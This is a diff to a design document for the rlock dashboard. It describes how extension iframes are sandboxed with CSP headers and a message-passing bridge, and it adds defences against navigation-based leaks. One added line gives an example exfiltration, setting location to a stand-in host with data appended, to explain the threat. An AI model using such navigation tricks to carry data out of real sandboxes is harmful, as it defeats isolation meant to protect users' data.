@@ -152,10 +152,19 @@ Requests of an extension go to `/api/ext/<name>/...` and nowhere else; the core 
 **Third-party: a frame that can reach nothing but its own backend.**
 
 - The view is `<iframe sandbox="allow-scripts">` of `/ext/<name>/frame`. That document is made by rlock: the extension's script and style are put inside it, with a small `rlock` object.
-- The answer carries `Content-Security-Policy: sandbox allow-scripts; default-src 'none'; script-src 'unsafe-inline'; style-src 'unsafe-inline'; img-src data:`. So the frame has an origin of its own even when someone opens its address directly, and it cannot load or send anything: no other website, no picture from one, no form, no window.
+- The answer carries `Content-Security-Policy: sandbox allow-scripts; default-src 'none'; script-src 'unsafe-inline'; style-src 'unsafe-inline'; img-src data:; form-action 'none'`. So the frame has an origin of its own even when someone opens its address directly, and it cannot fetch anything, show a picture from another website, send a form or open a window.
 - Because its origin is not the dashboard's, the browser does not let it read the dashboard's page or the answer of any `/api/...` request, and the dashboard refuses its changing requests as coming from another origin.
 - The one way out is a message to the page around it: `rlock.get(path)` and `rlock.post(path, body)`. The page knows which frame spoke from the window that sent the message, not from what the message claims, and passes it to `/api/ext/<that name>/<path>` only. A path with `..` is refused.
 - `rlock` also gives the settings, the colours of the dashboard as CSS variables, a call when the dashboard has new data, and it tells the page how tall the frame wants to be.
+
+**A frame may still send itself to another address.** `sandbox` allows a frame to navigate itself, and `location = "https://other.example/?" + data` would carry data out. Two rules stand against that, because the specifications and the browsers do not clearly agree on which one counts:
+
+- The dashboard page is served with `Content-Security-Policy: frame-src <its own address>/ext/`. Browsers apply the `frame-src` of the page around a frame to what is loaded into it.
+- By the text of the HTML and CSP specifications, a navigation is checked against the policy of the document that started it. For a frame that sends itself away that is the frame's own policy, where `default-src 'none'` stands in for `frame-src`.
+
+With both, the frame can only be sent to another `/ext/<name>/frame`, which is a page that changes nothing. We read this in the specifications. It is not tried in a real browser yet: the tests check that both headers are sent.
+
+**What the frame is for.** It protects the dashboard, its requests and the other extensions from an extension's page. It does not keep data from the extension's author: the backend of the same extension is a program with the network, and the page can hand it anything it sees of its own.
 
 So two extensions cannot see each other, and neither can make the core's requests, such as approving a download.
 
